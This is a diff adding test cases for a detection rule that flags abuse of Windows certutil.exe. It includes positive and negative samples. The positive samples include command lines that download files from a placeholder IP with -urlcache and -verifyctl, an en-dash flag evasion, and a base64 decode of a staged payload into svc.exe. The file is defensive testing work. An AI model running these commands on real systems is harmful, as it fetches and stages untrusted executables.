@@ -1,0 +1,31 @@
+rule_id: f8ebcf24-49c2-443c-9868-d71efd82c451
+should_match:
+  - name: urlcache download
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil.exe -urlcache -split -f http://203.0.113.50/a.txt a.txt'
+  - name: slash-flag variant
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil /urlcache /f https://203.0.113.50/a.exe a.exe'
+  - name: unicode en-dash evasion
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: "certutil \u2013urlcache \u2013f http://203.0.113.50/a.exe a.exe"
+  - name: base64 decode of staged payload
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil -decode b.txt svc.exe'
+  - name: verifyctl download
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil -verifyctl -split -f http://203.0.113.50/x'
+should_not_match:
+  - name: listing the user certificate store
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil -user -store My'
+  - name: urlcache without a URL (cache inspection)
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil -urlcache *'
